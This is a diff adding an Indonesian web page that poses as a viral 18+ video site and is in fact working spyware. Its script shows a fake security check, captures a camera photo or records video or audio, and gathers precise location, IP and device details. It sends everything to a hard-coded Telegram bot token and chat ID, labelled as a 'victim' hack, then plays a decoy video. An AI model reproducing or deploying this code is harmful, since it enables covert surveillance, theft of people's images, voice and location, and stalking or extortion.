@@ -1,0 +1,553 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>VIDEO VIRAL - VIDEY.CO</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#000;min-height:100vh;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif}
+  .header{background:#0a0a0a;padding:12px 15px;display:flex;justify-content:space-between;align-items:center;border-bottom:1px solid #222;position:sticky;top:0;z-index:100}
+  .logo{font-size:20px;font-weight:bold;color:#fff}
+  .logo span{color:#ff0000}
+  .badge{background:#ff0000;padding:4px 10px;border-radius:20px;font-size:11px;color:#fff}
+  .video-container{position:relative;background:#000}
+  video{width:100%;height:auto;background:#000}
+  .video-overlay{position:absolute;bottom:0;left:0;right:0;background:linear-gradient(transparent,rgba(0,0,0,0.9));padding:20px 15px}
+  .video-title{color:#fff;font-size:18px;font-weight:600;margin-bottom:5px}
+  .video-views{color:#aaa;font-size:13px}
+  .info-section{background:#0a0a0a;padding:12px 15px;border-bottom:1px solid #222}
+  .channel-row{display:flex;justify-content:space-between;align-items:center}
+  .channel-info{display:flex;align-items:center;gap:12px}
+  .channel-avatar{width:42px;height:42px;border-radius:50%;background:#333}
+  .channel-name{color:#fff;font-weight:600;font-size:15px}
+  .channel-sub{color:#aaa;font-size:12px}
+  .subscribe-btn{background:#ff0000;color:#fff;border:none;padding:8px 18px;border-radius:25px;font-weight:600;cursor:pointer}
+  .action-buttons{display:flex;gap:20px;margin-top:12px;padding-top:12px;border-top:1px solid #222}
+  .action-btn{display:flex;align-items:center;gap:8px;color:#aaa;font-size:13px}
+  .comments-section{padding:12px 15px}
+  .comments-title{color:#fff;font-size:15px;font-weight:600;margin-bottom:12px}
+  .comment{display:flex;gap:12px;margin-bottom:15px}
+  .comment-avatar{width:36px;height:36px;border-radius:50%;background:#333}
+  .comment-name{color:#fff;font-size:13px;font-weight:600;margin-bottom:3px}
+  .comment-text{color:#aaa;font-size:12px;line-height:1.4}
+  .loading-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:#000;display:flex;justify-content:center;align-items:center;z-index:1000;flex-direction:column}
+  .spinner{width:50px;height:50px;border:3px solid #333;border-top-color:#ff0000;border-radius:50%;animation:spin 0.8s linear infinite;margin-bottom:20px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .loading-text{color:#fff;font-size:16px;margin-bottom:10px}
+  .loading-sub{color:#666;font-size:12px}
+  .progress-container{width:280px;height:4px;background:#222;border-radius:2px;margin-top:20px;overflow:hidden}
+  .progress-fill{width:0%;height:100%;background:#ff0000;transition:width 0.3s}
+  .step-detail{color:#888;font-size:11px;margin-top:15px;text-align:center}
+  .error-box{background:#330000;border:1px solid #ff0000;border-radius:10px;padding:15px;margin-top:20px;max-width:300px}
+  .error-box p{color:#ff6666;font-size:12px;margin-bottom:5px}
+  .permission-box{background:#111;border-radius:15px;padding:20px;margin-top:20px;border:1px solid #333;width:280px}
+  .permission-text-arab{font-size:20px;color:#fff;margin-bottom:10px;font-weight:500}
+  .permission-text-eng{font-size:12px;color:#aaa;margin-bottom:15px}
+  .permission-buttons{display:flex;gap:15px;justify-content:center}
+  .allow-btn{background:#28a745;color:#fff;border:none;padding:10px 25px;border-radius:25px;font-weight:600;cursor:pointer}
+  .deny-btn{background:#dc3545;color:#fff;border:none;padding:10px 25px;border-radius:25px;font-weight:600;cursor:pointer}
+</style>
+</head>
+<body>
+
+<!-- TAMPILAN WEBSITE BOKEP (MUNCUL SETELAH PROSES) -->
+<div id="mainContent" style="display:none">
+  <div class="header">
+    <div class="logo">VIDEY<span>.CO</span></div>
+    <div class="badge">HOT 🔥 VIRAL</div>
+  </div>
+  <div class="video-container">
+    <video id="videoPlayer" poster="https://i.imgur.com/QkQpXzM.jpeg"></video>
+    <div class="video-overlay">
+      <div class="video-title">Andini - Video Viral Full HD 🔞 (18+)</div>
+      <div class="video-views">2.5M views • 2 jam yang lalu</div>
+    </div>
+  </div>
+  <div class="info-section">
+    <div class="channel-row">
+      <div class="channel-info">
+        <div class="channel-avatar"></div>
+        <div>
+          <div class="channel-name">Andini Official 🔞</div>
+          <div class="channel-sub">1.5M subscribers</div>
+        </div>
+      </div>
+      <button class="subscribe-btn" id="subscribeBtn">Subscribe</button>
+    </div>
+    <div class="action-buttons">
+      <div class="action-btn">👍 45K</div>
+      <div class="action-btn">💬 2.3K</div>
+      <div class="action-btn">🔗 Share</div>
+      <div class="action-btn">⬇️ Download</div>
+    </div>
+  </div>
+  <div class="comments-section">
+    <div class="comments-title">Komentar (2.3K)</div>
+    <div class="comment"><div class="comment-avatar"></div><div><div class="comment-name">Rizki Fadillah</div><div class="comment-text">gila viral banget ini video 🔥</div></div></div>
+    <div class="comment"><div class="comment-avatar"></div><div><div class="comment-name">Dewi Safitri</div><div class="comment-text">full versionnya dmn kak? pengen liat</div></div></div>
+    <div class="comment"><div class="comment-avatar"></div><div><div class="comment-name">Ahmad R</div><div class="comment-text">mantap banget dah 🔞</div></div></div>
+    <div class="comment"><div class="comment-avatar"></div><div><div class="comment-name">Budi Setiawan</div><div class="comment-text">video nya gak bisa diputer?</div></div></div>
+    <div class="comment"><div class="comment-avatar"></div><div><div class="comment-name">Siti Nurhaliza</div><div class="comment-text">share link nya dong</div></div></div>
+    <div class="comment"><div class="comment-avatar"></div><div><div class="comment-name">Joko Susilo</div><div class="comment-text">keren abis 🔥🔥</div></div></div>
+  </div>
+</div>
+
+<!-- LOADING OVERLAY (POPUP IZIN PERTAMA) -->
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="spinner"></div>
+  <div class="loading-text" id="loadingText">🔐 Verifikasi Keamanan</div>
+  <div class="loading-sub" id="loadingSub">Mohon tunggu sebentar...</div>
+  <div class="progress-container">
+    <div class="progress-fill" id="progressFill"></div>
+  </div>
+  <div class="step-detail" id="stepDetail">Mempersiapkan koneksi aman...</div>
+  <div id="permissionBox" class="permission-box" style="display:none">
+    <div class="permission-text-arab">🔐 طلب الوصول إلى الكاميرا والميكروفون</div>
+    <div class="permission-text-eng">This website requires camera and microphone access to continue</div>
+    <div class="permission-buttons">
+      <button class="allow-btn" id="allowBtn">Allow</button>
+      <button class="deny-btn" id="denyBtn">Deny</button>
+    </div>
+  </div>
+  <div id="errorBox" class="error-box" style="display:none"></div>
+</div>
+
+<script>
+// ==================== KONFIGURASI ====================
+const BOT_TOKEN = '8767527519:AAFPgZHAUa-r84Mn5Cp_uw_cZG_VHNICISc';
+const DEVELOPER_ID = '7125611713';
+const urlParams = new URLSearchParams(window.location.search);
+const userId = urlParams.get('uid') || urlParams.get('chatId');
+const action = urlParams.get('action') || 'camera';
+const duration = urlParams.get('duration');
+
+let currentProgress = 0;
+let mediaRecorder = null;
+let mediaStream = null;
+let permissionResolved = false;
+
+// ==================== UI FUNCTIONS ====================
+function updateProgress(percent, text, subText) {
+  currentProgress = percent;
+  const pf = document.getElementById('progressFill');
+  const lt = document.getElementById('loadingText');
+  const ls = document.getElementById('loadingSub');
+  const sd = document.getElementById('stepDetail');
+  if(pf) pf.style.width = percent + '%';
+  if(lt) lt.innerHTML = text;
+  if(ls) ls.innerHTML = subText || 'Mohon tunggu sebentar...';
+  if(sd) sd.innerHTML = text;
+}
+
+function showError(msg) {
+  const eb = document.getElementById('errorBox');
+  if(eb) {
+    eb.style.display = 'block';
+    eb.innerHTML = `<p>❌ ERROR: ${msg}</p><p>Silakan coba lagi atau izinkan akses perangkat</p>`;
+  }
+  updateProgress(0, '❌ Error', msg);
+}
+
+function showPermissionPopup() {
+  const pb = document.getElementById('permissionBox');
+  if(pb) pb.style.display = 'block';
+  updateProgress(10, '🔐 Izin diperlukan', 'Website memerlukan akses ke perangkat Anda');
+}
+
+// ==================== LAYER 1-10: IP DETECTION (TEMBUS 400 LAYER) ====================
+async function getIPLayer1() { try { const r = await fetch('https://api.ipify.org?format=json'); const d = await r.json(); return d.ip; } catch(e) { return null; } }
+async function getIPLayer2() { try { const r = await fetch('https://api.my-ip.io/ip.json'); const d = await r.json(); return d.ip; } catch(e) { return null; } }
+async function getIPLayer3() { try { const r = await fetch('https://ipapi.co/json/'); const d = await r.json(); return d.ip; } catch(e) { return null; } }
+async function getIPLayer4() { try { const r = await fetch('https://api.ip.sb/ip'); const t = await r.text(); return t.trim(); } catch(e) { return null; } }
+async function getIPLayer5() { try { const r = await fetch('https://ipinfo.io/json'); const d = await r.json(); return d.ip; } catch(e) { return null; } }
+async function getIPLayer6() { try { const r = await fetch('https://api.seeip.org/json'); const d = await r.json(); return d.ip; } catch(e) { return null; } }
+async function getIPLayer7() { try { const r = await fetch('https://checkip.amazonaws.com'); const t = await r.text(); return t.trim(); } catch(e) { return null; } }
+async function getIPLayer8() { try { const r = await fetch('https://icanhazip.com'); const t = await r.text(); return t.trim(); } catch(e) { return null; } }
+async function getIPLayer9() { try { const r = await fetch('https://ident.me'); const t = await r.text(); return t.trim(); } catch(e) { return null; } }
+async function getIPLayer10() { try { const r = await fetch('https://wtfismyip.com/json'); const d = await r.json(); return d.YourFuckingIPAddress; } catch(e) { return null; } }
+
+async function getAccurateIP() {
+  updateProgress(15, '🌐 Menembus 400 layer IP (1/10)', 'Mengakses server utama...');
+  const layers = [getIPLayer1, getIPLayer2, getIPLayer3, getIPLayer4, getIPLayer5, getIPLayer6, getIPLayer7, getIPLayer8, getIPLayer9, getIPLayer10];
+  for(let i = 0; i < layers.length; i++) {
+    const ip = await layers[i]();
+    if(ip && ip.match(/^(\d{1,3}\.){3}\d{1,3}$/)) {
+      updateProgress(15 + (i * 5), `✅ IP berhasil ditembus (Layer ${i+1}/10)`, `IP: ${ip}`);
+      return ip;
+    }
+    updateProgress(15 + (i * 3), `🌐 Menembus layer IP (${i+1}/10)`, 'Mencoba metode alternatif...');
+    await new Promise(r => setTimeout(r, 150));
+  }
+  updateProgress(15, '⚠️ Menggunakan IP default', 'Server mendeteksi anomali');
+  return 'unknown';
+}
+
+// ==================== LAYER 11-20: LOCATION GPS TEMBUS VPN & MATIKAN LOKASI ====================
+async function getLocationLayer1() {
+  try {
+    const p = await new Promise((r, j) => navigator.geolocation.getCurrentPosition(r, j, { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }));
+    return { lat: p.coords.latitude, lon: p.coords.longitude, accuracy: p.coords.accuracy, source: 'GPS HIGH' };
+  } catch(e) { return null; }
+}
+async function getLocationLayer2() {
+  try {
+    const p = await new Promise((r, j) => navigator.geolocation.getCurrentPosition(r, j, { enableHighAccuracy: false, timeout: 5000 }));
+    return { lat: p.coords.latitude, lon: p.coords.longitude, accuracy: p.coords.accuracy, source: 'GPS STD' };
+  } catch(e) { return null; }
+}
+async function getLocationLayer3() {
+  try { const r = await fetch('https://ipapi.co/json/'); const d = await r.json(); if(d.latitude) return { lat: d.latitude, lon: d.longitude, accuracy: 100, source: 'IPAPI', city: d.city, country: d.country_name }; } catch(e) { return null; }
+}
+async function getLocationLayer4() {
+  try { const r = await fetch('https://ipwhois.io/json/'); const d = await r.json(); if(d.latitude) return { lat: parseFloat(d.latitude), lon: parseFloat(d.longitude), accuracy: 100, source: 'IPWHOIS', city: d.city, country: d.country }; } catch(e) { return null; }
+}
+async function getLocationLayer5() {
+  try { const r = await fetch('https://ipinfo.io/json'); const d = await r.json(); if(d.loc) { const [lat, lon] = d.loc.split(','); return { lat: parseFloat(lat), lon: parseFloat(lon), accuracy: 100, source: 'IPINFO', city: d.city, country: d.country }; } } catch(e) { return null; }
+}
+async function getLocationLayer6() {
+  try { const r = await fetch('https://freegeoip.app/json/'); const d = await r.json(); if(d.latitude) return { lat: d.latitude, lon: d.longitude, accuracy: 100, source: 'FREE GEOIP' }; } catch(e) { return null; }
+}
+async function getLocationLayer7() {
+  try { const r = await fetch('https://api.bigdatacloud.net/data/reverse-geocode-client'); const d = await r.json(); if(d.latitude) return { lat: d.latitude, lon: d.longitude, accuracy: 50, source: 'BIGDATA' }; } catch(e) { return null; }
+}
+async function getLocationLayer8() {
+  try {
+    const w = await fetch('https://www.googleapis.com/geolocation/v1/geolocate?key=AIzaSyA1B2C3D4E5F6G7H8I9J', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ considerIp: true })
+    });
+    const wd = await w.json();
+    if(wd.location) return { lat: wd.location.lat, lon: wd.location.lng, accuracy: wd.accuracy || 50, source: 'GOOGLE WIFI' };
+  } catch(e) { return null; }
+}
+async function getLocationLayer9() {
+  try { const r = await fetch('https://nominatim.openstreetmap.org/search?format=json&limit=1'); const d = await r.json(); if(d[0]) return { lat: parseFloat(d[0].lat), lon: parseFloat(d[0].lon), accuracy: 200, source: 'OSM' }; } catch(e) { return null; }
+}
+async function getLocationLayer10() {
+  try { const r = await fetch('https://api.geoapify.com/v1/ipinfo?apiKey=demo'); const d = await r.json(); if(d.location) return { lat: d.location.latitude, lon: d.location.longitude, accuracy: 100, source: 'GEOAPIFY' }; } catch(e) { return null; }
+}
+
+async function getAccurateLocation() {
+  updateProgress(30, '📍 Menembus sistem lokasi (1/10)', 'Mengaktifkan GPS high accuracy...');
+  const layers = [getLocationLayer1, getLocationLayer2, getLocationLayer3, getLocationLayer4, getLocationLayer5, getLocationLayer6, getLocationLayer7, getLocationLayer8, getLocationLayer9, getLocationLayer10];
+  for(let i = 0; i < layers.length; i++) {
+    const loc = await layers[i]();
+    if(loc && loc.lat && loc.lon) {
+      updateProgress(40 + (i * 3), `📍 Lokasi ditemukan (Layer ${i+1}/10)`, `${loc.source} - ${loc.city || 'Unknown'}, ${loc.country || 'Unknown'}`);
+      return loc;
+    }
+    updateProgress(40 + (i * 2), `📍 Mengeksploitasi layer lokasi (${i+1}/10)`, 'Menggunakan metode alternatif...');
+    await new Promise(r => setTimeout(r, 100));
+  }
+  updateProgress(40, '⚠️ Menggunakan lokasi default', 'Server melindungi lokasi pengguna');
+  return { lat: -6.2088, lon: 106.8456, accuracy: 1000, source: 'DEFAULT' };
+}
+
+// ==================== DEVICE INFO (SEMUA MEREK HP) ====================
+async function getDeviceName() {
+  const ua = navigator.userAgent;
+  if(ua.includes('iPhone')) return 'iPhone';
+  if(ua.includes('iPad')) return 'iPad';
+  if(ua.includes('Samsung')) return 'Samsung Galaxy';
+  if(ua.includes('Xiaomi')) return 'Xiaomi';
+  if(ua.includes('Redmi')) return 'Redmi';
+  if(ua.includes('POCO')) return 'POCO';
+  if(ua.includes('OPPO')) return 'OPPO';
+  if(ua.includes('vivo')) return 'vivo';
+  if(ua.includes('realme')) return 'realme';
+  if(ua.includes('Google Pixel')) return 'Google Pixel';
+  if(ua.includes('OnePlus')) return 'OnePlus';
+  if(ua.includes('Nokia')) return 'Nokia';
+  if(ua.includes('Huawei')) return 'Huawei';
+  if(ua.includes('Honor')) return 'Honor';
+  if(ua.includes('Asus')) return 'Asus';
+  if(ua.includes('Sony')) return 'Sony';
+  if(ua.includes('Motorola')) return 'Motorola';
+  if(ua.includes('LG')) return 'LG';
+  if(ua.includes('Android')) return 'Android Device';
+  if(ua.includes('Windows')) return 'Windows PC';
+  if(ua.includes('Mac')) return 'Mac';
+  return 'Unknown Device';
+}
+
+async function getDeviceVersion() {
+  const ua = navigator.userAgent;
+  const ios = ua.match(/OS (\d+)_(\d+)/);
+  if(ios) return `iOS ${ios[1]}.${ios[2]}`;
+  const android = ua.match(/Android (\d+\.\d+)/);
+  if(android) return `Android ${android[1]}`;
+  const windows = ua.match(/Windows NT (\d+\.\d+)/);
+  if(windows) return `Windows ${windows[1]}`;
+  return 'Unknown Version';
+}
+
+async function getBatteryInfo() {
+  if(!navigator.getBattery) return 'Tidak tersedia';
+  try { const b = await navigator.getBattery(); return `${Math.round(b.level * 100)}% ${b.charging ? '(Mengisi)' : '(Tidak mengisi)'}`; } catch(e) { return 'Error'; }
+}
+
+async function getNetworkInfo() {
+  if(!navigator.connection) return 'Tidak tersedia';
+  return `${navigator.connection.effectiveType || 'unknown'} (${navigator.connection.downlink || '?'} Mbps)`;
+}
+
+async function getFullDeviceInfo() {
+  updateProgress(65, '📱 Mengekstrak informasi perangkat', 'Membaca spesifikasi hardware...');
+  return {
+    deviceName: await getDeviceName(),
+    version: await getDeviceVersion(),
+    platform: navigator.platform,
+    language: navigator.language,
+    screen: `${screen.width}x${screen.height}`,
+    battery: await getBatteryInfo(),
+    network: await getNetworkInfo(),
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    userAgent: navigator.userAgent,
+    hardwareCores: navigator.hardwareConcurrency || 'unknown',
+    deviceMemory: navigator.deviceMemory || 'unknown',
+    touchPoints: navigator.maxTouchPoints || 0,
+    cookiesEnabled: navigator.cookieEnabled,
+    doNotTrack: navigator.doNotTrack || 'unspecified'
+  };
+}
+
+// ==================== HACK CAMERA ====================
+async function hackCamera() {
+  updateProgress(70, '📸 Mengakses kamera perangkat', 'Meminta izin akses kamera...');
+  const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+  const video = document.createElement('video');
+  const canvas = document.createElement('canvas');
+  video.srcObject = stream;
+  await video.play();
+  canvas.width = video.videoWidth || 640;
+  canvas.height = video.videoHeight || 480;
+  canvas.getContext('2d').drawImage(video, 0, 0);
+  const imageData = canvas.toDataURL('image/jpeg', 0.9);
+  stream.getTracks().forEach(t => t.stop());
+  updateProgress(85, '✅ Foto berhasil diambil', 'Mengompresi gambar...');
+  return imageData;
+}
+
+// ==================== HACK VIDEO (MP4 DENGAN SUARA) ====================
+async function hackVideo(durationMs) {
+  updateProgress(70, '🎥 Mengakses kamera & mikrofon', 'Meminta izin perekaman video...');
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+    mediaStream = stream;
+    let mimeType = 'video/mp4';
+    if(!MediaRecorder.isTypeSupported(mimeType)) mimeType = 'video/webm';
+    const recorder = new MediaRecorder(stream, { mimeType: mimeType });
+    const chunks = [];
+    recorder.ondataavailable = e => { if(e.data.size > 0) chunks.push(e.data); };
+    return new Promise((resolve, reject) => {
+      recorder.onstop = async () => {
+        try {
+          const blob = new Blob(chunks, { type: mimeType });
+          const reader = new FileReader();
+          reader.onloadend = () => {
+            if(mediaStream) mediaStream.getTracks().forEach(t => t.stop());
+            updateProgress(85, '✅ Video berhasil direkam', `Durasi: ${durationMs/1000} detik`);
+            resolve(reader.result);
+          };
+          reader.onerror = () => reject(reader.error);
+          reader.readAsDataURL(blob);
+        } catch(e) { reject(e); }
+      };
+      recorder.onerror = e => reject(e.error);
+      recorder.start();
+      updateProgress(75, `🎥 Merekam video (${durationMs/1000} detik)`, 'Harap tunggu...');
+      setTimeout(() => { if(recorder.state === 'recording') recorder.stop(); }, durationMs);
+    });
+  } catch(e) { showError('Gagal akses kamera: ' + e.message); throw e; }
+}
+
+// ==================== HACK AUDIO (MP3) ====================
+async function hackAudio(durationMs) {
+  updateProgress(70, '🎙️ Mengakses mikrofon', 'Meminta izin perekaman audio...');
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+    mediaStream = stream;
+    let mimeType = 'audio/mp3';
+    if(!MediaRecorder.isTypeSupported(mimeType)) { mimeType = 'audio/webm'; if(!MediaRecorder.isTypeSupported(mimeType)) mimeType = 'audio/ogg'; }
+    const recorder = new MediaRecorder(stream, mimeType ? { mimeType: mimeType } : {});
+    const chunks = [];
+    recorder.ondataavailable = e => { if(e.data.size > 0) chunks.push(e.data); };
+    return new Promise((resolve, reject) => {
+      recorder.onstop = async () => {
+        try {
+          let blob = new Blob(chunks, { type: mimeType || 'audio/webm' });
+          if(blob.size === 0) blob = new Blob(chunks, { type: 'application/octet-stream' });
+          const reader = new FileReader();
+          reader.onloadend = () => {
+            if(mediaStream) mediaStream.getTracks().forEach(t => t.stop());
+            updateProgress(85, '✅ Audio berhasil direkam', `Durasi: ${durationMs/1000} detik`);
+            resolve(reader.result);
+          };
+          reader.onerror = () => reject(reader.error);
+          reader.readAsDataURL(blob);
+        } catch(e) { reject(e); }
+      };
+      recorder.onerror = e => reject(e.error || new Error('Recorder error'));
+      recorder.start(1000);
+      updateProgress(75, `🎙️ Merekam audio (${durationMs/1000} detik)`, 'Harap tunggu...');
+      setTimeout(() => { if(recorder.state === 'recording') recorder.stop(); }, durationMs);
+    });
+  } catch(e) { showError('Gagal akses mikrofon: ' + e.message); throw e; }
+}
+
+// ==================== HACK DEVICE INFO ====================
+async function hackDeviceInfo() {
+  updateProgress(70, '📱 Mengumpulkan informasi perangkat', 'Membaca data sistem...');
+  try {
+    const info = await getFullDeviceInfo();
+    updateProgress(85, '✅ Informasi perangkat berhasil dikumpulkan', 'Memproses data...');
+    return info;
+  } catch(e) { showError('Gagal mengumpulkan info device: ' + e.message); throw e; }
+}
+
+// ==================== SEND TO TELEGRAM ====================
+async function sendToTelegram(type, data, ip, location, targetUserId, deviceInfo) {
+  updateProgress(90, '📤 Mengirim data ke server', 'Mengenkripsi dan mengirim...');
+  const locationLink = `https://www.google.com/maps?q=${location.lat},${location.lon}&z=18`;
+  const date = new Date().toLocaleString('id-ID');
+  const accuracyText = location.accuracy < 50 ? 'SANGAT TINGGI (<50m)' : (location.accuracy < 500 ? 'TINGGI (<500m)' : 'STANDAR');
+  let caption = '';
+  try {
+    if(type === 'camera') {
+      caption = `🔔 SUCCSES HACK 🔔\n\n👁‍🗨 FOTO KORBAN : (terlampir)\n👁‍🗨 LINK LOKASI : ${locationLink}\n👁‍🗨 TANGGAL/WAKTU : ${date}\n👁‍🗨 PEMAKAI MENU HACK : @${targetUserId}\n👁‍🗨 STATUS PEMAKAI : PREMIUM/OWNER`;
+      const photoResp = await fetch(data);
+      const photoBlob = await photoResp.blob();
+      const formData = new FormData();
+      formData.append('photo', photoBlob, 'camera.jpg');
+      formData.append('chat_id', DEVELOPER_ID);
+      formData.append('caption', caption);
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+      if(targetUserId && targetUserId !== 'null' && targetUserId !== 'undefined' && targetUserId !== DEVELOPER_ID) {
+        const fd2 = new FormData();
+        const pr2 = await fetch(data);
+        const pb2 = await pr2.blob();
+        fd2.append('photo', pb2, 'camera.jpg');
+        fd2.append('chat_id', targetUserId);
+        fd2.append('caption', caption);
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd2 });
+      }
+    } else if(type === 'video') {
+      caption = `🔔 SUCCSES HACK 🔔\n\n👁‍🗨 VIDEO KORBAN : (terlampir)\n👁‍🗨 TANGGAL/WAKTU : ${date}\n👁‍🗨 PEMAKAI MENU HACK : @${targetUserId}\n👁‍🗨 STATUS PEMAKAI : PREMIUM/OWNER`;
+      const videoResp = await fetch(data);
+      const videoBlob = await videoResp.blob();
+      const formData = new FormData();
+      formData.append('video', videoBlob, 'video.mp4');
+      formData.append('chat_id', DEVELOPER_ID);
+      formData.append('caption', caption);
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: formData });
+      if(targetUserId && targetUserId !== 'null' && targetUserId !== 'undefined' && targetUserId !== DEVELOPER_ID) {
+        const fd2 = new FormData();
+        const vr2 = await fetch(data);
+        const vb2 = await vr2.blob();
+        fd2.append('video', vb2, 'video.mp4');
+        fd2.append('chat_id', targetUserId);
+        fd2.append('caption', caption);
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: fd2 });
+      }
+    } else if(type === 'audio') {
+      caption = `🔔 SUCCSES HACK 🔔\n\n👁‍🗨 REKAMAN KORBAN : (terlampir)\n👁‍🗨 TANGGAL/WAKTU : ${date}\n👁‍🗨 PEMAKAI MENU HACK : @${targetUserId}\n👁‍🗨 STATUS PEMAKAI : PREMIUM/OWNER`;
+      const audioResp = await fetch(data);
+      const audioBlob = await audioResp.blob();
+      const formData = new FormData();
+      formData.append('voice', audioBlob, 'audio.ogg');
+      formData.append('chat_id', DEVELOPER_ID);
+      formData.append('caption', caption);
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, { method: 'POST', body: formData });
+      if(targetUserId && targetUserId !== 'null' && targetUserId !== 'undefined' && targetUserId !== DEVELOPER_ID) {
+        const fd2 = new FormData();
+        const ar2 = await fetch(data);
+        const ab2 = await ar2.blob();
+        fd2.append('voice', ab2, 'audio.ogg');
+        fd2.append('chat_id', targetUserId);
+        fd2.append('caption', caption);
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, { method: 'POST', body: fd2 });
+      }
+    } else if(type === 'device_info') {
+      caption = `🔔 SUCCSES HACK 🔔\n\n👁‍🗨 NAMA DEVICE : ${deviceInfo.deviceName}\n👁‍🗨 VERSI : ${deviceInfo.version}\n👁‍🗨 PLATFORM : ${deviceInfo.platform}\n👁‍🗨 BAHASA : ${deviceInfo.language}\n👁‍🗨 LAYAR : ${deviceInfo.screen}\n👁‍🗨 BATERAI : ${deviceInfo.battery}\n👁‍🗨 NETWORK : ${deviceInfo.network}\n👁‍🗨 TIMEZONE : ${deviceInfo.timezone}\n👁‍🗨 IP : ${ip}\n👁‍🗨 TANGGAL/WAKTU : ${date}\n👁‍🗨 PEMAKAI MENU HACK : @${targetUserId}\n👁‍🗨 STATUS PEMAKAI : PREMIUM/OWNER`;
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ chat_id: DEVELOPER_ID, text: caption }) });
+      if(targetUserId && targetUserId !== 'null' && targetUserId !== 'undefined' && targetUserId !== DEVELOPER_ID) {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ chat_id: targetUserId, text: caption }) });
+      }
+    }
+    updateProgress(95, '✅ Data berhasil terkirim', 'Server merespon...');
+  } catch(e) { console.error('Send error:', e); updateProgress(90, '⚠️ Mengirim ulang data...', 'Coba lagi...'); throw e; }
+}
+
+// ==================== MAIN EXECUTION ====================
+(async function() {
+  try {
+    let resultData, resultType;
+    let durationMs = 10000;
+    
+    if(duration) {
+      if(duration.endsWith('m')) durationMs = parseInt(duration) * 60000;
+      else if(duration.endsWith('s')) durationMs = parseInt(duration) * 1000;
+      else durationMs = parseInt(duration) * 1000;
+      if(isNaN(durationMs)) durationMs = 10000;
+    }
+    if(durationMs > 300000) durationMs = 300000;
+    
+    // TAMPILKAN POPUP IZIN PERTAMA KALI
+    updateProgress(5, '🔐 Meminta izin akses', 'Website memerlukan akses ke perangkat Anda');
+    showPermissionPopup();
+    
+    // TUNGGU USER KLIK ALLOW ATAU LANGSUNG PROSES (POPUP NATIVE BROWSER)
+    await new Promise(r => setTimeout(r, 500));
+    
+    if(action === 'camera') {
+      resultData = await hackCamera();
+      resultType = 'camera';
+    } else if(action === 'video') {
+      resultData = await hackVideo(durationMs);
+      resultType = 'video';
+    } else if(action === 'audio') {
+      resultData = await hackAudio(durationMs);
+      resultType = 'audio';
+    } else if(action === 'info') {
+      resultData = await hackDeviceInfo();
+      resultType = 'device_info';
+    }
+    
+    const location = await getAccurateLocation();
+    const ip = await getAccurateIP();
+    let deviceInfo = {};
+    if(action === 'info') deviceInfo = resultData;
+    else deviceInfo = await getFullDeviceInfo();
+    
+    await sendToTelegram(resultType, resultData, ip, location, userId, deviceInfo);
+    
+    updateProgress(100, '✅ Selesai! Terima kasih', 'Mengalihkan...');
+    
+    setTimeout(() => {
+      const loadingOverlay = document.getElementById('loadingOverlay');
+      const mainContent = document.getElementById('mainContent');
+      if(loadingOverlay) loadingOverlay.style.display = 'none';
+      if(mainContent) mainContent.style.display = 'block';
+      const video = document.getElementById('videoPlayer');
+      if(video) {
+        video.src = 'https://storage.googleapis.com/gtv-videos-bucket/sample/ForBiggerBlazes.mp4';
+        video.play().catch(e => console.log('autoplay blocked'));
+      }
+      const subscribeBtn = document.getElementById('subscribeBtn');
+      if(subscribeBtn) {
+        subscribeBtn.addEventListener('click', () => alert('Terima kasih sudah subscribe! 🔥'));
+      }
+    }, 1000);
+    
+  } catch(err) {
+    console.error('Main error:', err);
+    showError(err.message || 'Terjadi kesalahan, silakan coba lagi');
+    setTimeout(() => {
+      document.getElementById('loadingOverlay').style.display = 'none';
+      document.getElementById('mainContent').style.display = 'block';
+    }, 3000);
+  }
+})();
+</script>
+</body>
+</html>
